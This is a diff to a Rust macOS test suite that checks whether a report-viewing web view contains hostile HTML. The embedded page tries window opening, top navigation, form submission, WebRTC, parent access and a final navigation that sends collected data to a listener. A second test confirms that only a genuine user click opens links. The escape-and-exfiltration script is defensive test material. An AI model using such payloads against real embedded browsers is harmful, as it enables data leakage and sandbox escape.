@@ -5,7 +5,6 @@
 
 #[cfg(target_os = "macos")]
 #[path = "../src/report.rs"]
-#[allow(unsafe_code)]
 mod report;
 
 #[cfg(not(target_os = "macos"))]
@@ -18,6 +17,7 @@ fn main() {
 
 #[cfg(target_os = "macos")]
 mod mac {
+    use std::cell::RefCell;
     use std::ffi::{CStr, c_void};
     use std::net::{TcpListener, UdpSocket};
     use std::ptr::null_mut;
@@ -27,8 +27,11 @@ mod mac {
     use link::calls::files::{Artifact, Framed, Version};
     use link::wire::Time;
     use rune::raw_window_handle::{HasWindowHandle, RawWindowHandle};
-    use rune_objc::runtime::{AnyObject, NSUInteger};
-    use rune_objc::{NSString, RcBlock, Retained, autoreleasepool, lookup_class, msg_send};
+    use rune_objc::core_graphics::{CGPoint, CGRect, CGSize};
+    use rune_objc::runtime::{AnyObject, Class, Imp, NSInteger, NSUInteger, Sel};
+    use rune_objc::{
+        NO, NSString, RcBlock, Retained, autoreleasepool, lookup_class, msg_send, sel,
+    };
 
     /// Each try, then what became of it, again and again as the one who listens may come late.
     const HOSTILE: &str = r#"<!doctype html><body>
@@ -56,8 +59,9 @@ attempt("rtc", () => {
   p.createOffer().then((o) => p.setLocalDescription(o));
 });
 attempt("window", () => { did.opened = String(open("http://{at}/window")); });
-attempt("top", () => { top.location = "http://{at}/top"; });
-attempt("form", () => document.getElementById("f").submit());
+// Later: a page that goes elsewhere drops what it still asks for.
+setTimeout(() => attempt("form", () => document.getElementById("f").submit()), 800);
+setTimeout(() => attempt("top", () => { top.location = "http://{at}/top"; }), 1200);
 attempt("store", () => localStorage.setItem("a", "b"));
 attempt("parent", () => parent.document.title);
 attempt("own", () => { did.image = String(document.getElementById("own").naturalWidth); });
@@ -66,7 +70,7 @@ if (location.protocol !== "http:") setInterval(() => {
   parent.postMessage(JSON.stringify(did), "*");
 }, 100);
 // The last, as it would end the page: it leaves with what it knows.
-setTimeout(() => { did.left = "tried"; location = "http://{at}/leave?" + JSON.stringify(did); }, 1500);
+setTimeout(() => { did.left = "tried"; location = "http://{at}/leave?" + JSON.stringify(did); }, 1800);
 </script>"#;
 
     /// Who came, by what they asked for.
@@ -131,7 +135,7 @@ setTimeout(() => { did.left = "tried"; location = "http://{at}/leave?" + JSON.st
         autoreleasepool(|| unsafe { CFRunLoopRunInMode(kCFRunLoopDefaultMode, seconds, 0) });
     }
 
-    fn class(name: &CStr) -> &'static rune_objc::runtime::Class {
+    fn class(name: &CStr) -> &'static Class {
         lookup_class(name).expect("a class of the system's")
     }
 
@@ -190,37 +194,7 @@ setTimeout(() => { did.left = "tried"; location = "http://{at}/leave?" + JSON.st
             ];
         }
 
-        let html = page(&held);
-        let of = Arc::new(Artifact {
-            name: "tides".into(),
-            this: Version {
-                version: 1,
-                title: "Tides".into(),
-                format: "html".into(),
-                by: "Lead".into(),
-                at: Time(0),
-                bytes: html.len() as u64,
-            },
-            content: html,
-            versions: Vec::new(),
-        });
-        let slot = super::report::view(Framed::new(&of).unwrap()).expect("a web view of its own");
-        let RawWindowHandle::AppKit(host) = slot.window_handle().unwrap().as_raw() else {
-            panic!("no view of the Mac's");
-        };
-        // SAFETY: the slot's own live view, which has the web view as its only child.
-        let view: *mut AnyObject = unsafe {
-            let all: *mut AnyObject =
-                msg_send![host.ns_view.as_ptr().cast::<AnyObject>(), subviews];
-            assert_eq!(
-                {
-                    let n: NSUInteger = msg_send![all, count];
-                    n
-                },
-                1
-            );
-            msg_send![all, firstObject]
-        };
+        let (of, _slot, view) = shown(page(&held));
         let end = Instant::now() + Duration::from_secs(20);
         let mut last = String::new();
         // It listens until the page says it tried to leave, and a while longer for what is slow.
@@ -254,5 +228,141 @@ setTimeout(() => { did.left = "tried"; location = "http://{at}/leave?" + JSON.st
         let at = says(view, "location.href").unwrap_or_default();
         assert!(at.starts_with("fleetd-report://"), "{at}");
         println!("test a_hostile_report_reaches_nothing ... ok");
+        drop(of);
+        a_link_the_person_clicks_opens_in_the_browser();
+    }
+
+    /// The report, the slot and the web view in it.
+    fn shown(html: String) -> (Arc<Artifact>, rune::NativeView, *mut AnyObject) {
+        let of = Arc::new(Artifact {
+            name: "tides".into(),
+            this: Version {
+                version: 1,
+                title: "Tides".into(),
+                format: "html".into(),
+                by: "Lead".into(),
+                at: Time(0),
+                bytes: html.len() as u64,
+            },
+            content: html,
+            versions: Vec::new(),
+        });
+        let slot = super::report::view(Framed::new(&of).unwrap()).expect("a web view of its own");
+        let RawWindowHandle::AppKit(host) = slot.window_handle().unwrap().as_raw() else {
+            panic!("no view of the Mac's");
+        };
+        // SAFETY: the slot's own live view, which has the web view as its only child.
+        let view = unsafe {
+            let all: *mut AnyObject =
+                msg_send![host.ns_view.as_ptr().cast::<AnyObject>(), subviews];
+            let n: NSUInteger = msg_send![all, count];
+            assert_eq!(n, 1);
+            msg_send![all, firstObject]
+        };
+        (of, slot, view)
+    }
+
+    thread_local! {
+        static OPENED: RefCell<Vec<String>> = const { RefCell::new(Vec::new()) };
+    }
+
+    /// In the place of `-[NSWorkspace openURL:]`: written down, not opened.
+    unsafe extern "C-unwind" fn opens(_: *mut AnyObject, _: Sel, url: *mut AnyObject) -> bool {
+        // SAFETY: a live `NSURL`, on the main thread.
+        let to = unsafe {
+            let words: *mut AnyObject = msg_send![url, absoluteString];
+            CStr::from_ptr(msg_send![words, UTF8String])
+                .to_string_lossy()
+                .into_owned()
+        };
+        OPENED.with_borrow_mut(|all| all.push(to));
+        true
+    }
+
+    #[link(name = "objc")]
+    unsafe extern "C" {
+        fn class_replaceMethod(
+            of: *const Class,
+            name: Sel,
+            with: Imp,
+            types: *const std::ffi::c_char,
+        ) -> *const c_void;
+    }
+
+    fn a_link_the_person_clicks_opens_in_the_browser() {
+        // SAFETY: the same arguments as the method it stands in for, in this program only.
+        unsafe {
+            let with = std::mem::transmute::<
+                unsafe extern "C-unwind" fn(*mut AnyObject, Sel, *mut AnyObject) -> bool,
+                Imp,
+            >(opens);
+            class_replaceMethod(
+                class(c"NSWorkspace"),
+                sel!(openURL:),
+                with,
+                c"B@:@".as_ptr(),
+            );
+        }
+        let link = r#"<!doctype html><a href="https://tides.example/runs?a=1" style="position:fixed;inset:0">Runs</a>
+<script>document.querySelector("a").click(); open("https://tides.example/unasked");
+parent.postMessage({ fleetdArtifactLink: "https://tides.example/forged", key: "" }, "*");</script>"#;
+        let (_of, _slot, view) = shown(link.into());
+        let size = CGRect::new(
+            CGPoint { x: 0.0, y: 0.0 },
+            CGSize {
+                width: 400.0,
+                height: 300.0,
+            },
+        );
+        // SAFETY: on the main thread; the window is never closed, so nothing frees it before the program ends.
+        let window: *mut AnyObject = unsafe {
+            let window: *mut AnyObject = msg_send![class(c"NSWindow"), alloc];
+            let window: *mut AnyObject = msg_send![
+                window,
+                initWithContentRect: size,
+                styleMask: 0 as NSUInteger,
+                backing: 2 as NSUInteger,
+                defer: NO
+            ];
+            let content: *mut AnyObject = msg_send![window, contentView];
+            let (): () = msg_send![content, addSubview: view];
+            let (): () = msg_send![view, setFrame: size];
+            window
+        };
+        let end = Instant::now() + Duration::from_secs(20);
+        while Instant::now() < end && OPENED.with_borrow(Vec::is_empty) {
+            turn(0.5);
+            // Down, then up: a click as the person's, which the page can't make up.
+            for (kind, press) in [(1 as NSUInteger, 1.0_f32), (2, 0.0)] {
+                // SAFETY: a live window and view; the event is the pool's.
+                autoreleasepool(|| unsafe {
+                    let number: NSInteger = msg_send![window, windowNumber];
+                    let event: *mut AnyObject = msg_send![
+                        class(c"NSEvent"),
+                        mouseEventWithType: kind,
+                        location: CGPoint { x: 200.0, y: 150.0 },
+                        modifierFlags: 0 as NSUInteger,
+                        timestamp: 0.0_f64,
+                        windowNumber: number,
+                        context: null_mut::<AnyObject>(),
+                        eventNumber: 0 as NSInteger,
+                        clickCount: 1 as NSInteger,
+                        pressure: press
+                    ];
+                    if kind == 1 {
+                        let (): () = msg_send![view, mouseDown: event];
+                    } else {
+                        let (): () = msg_send![view, mouseUp: event];
+                    }
+                });
+            }
+            turn(0.5);
+        }
+        let mut opened = OPENED.take();
+        opened.dedup();
+        assert_eq!(opened, ["https://tides.example/runs?a=1"]);
+        let at = says(view, "location.href").unwrap_or_default();
+        assert!(at.starts_with("fleetd-report://"), "{at}");
+        println!("test a_link_the_person_clicks_opens_in_the_browser ... ok");
     }
 }
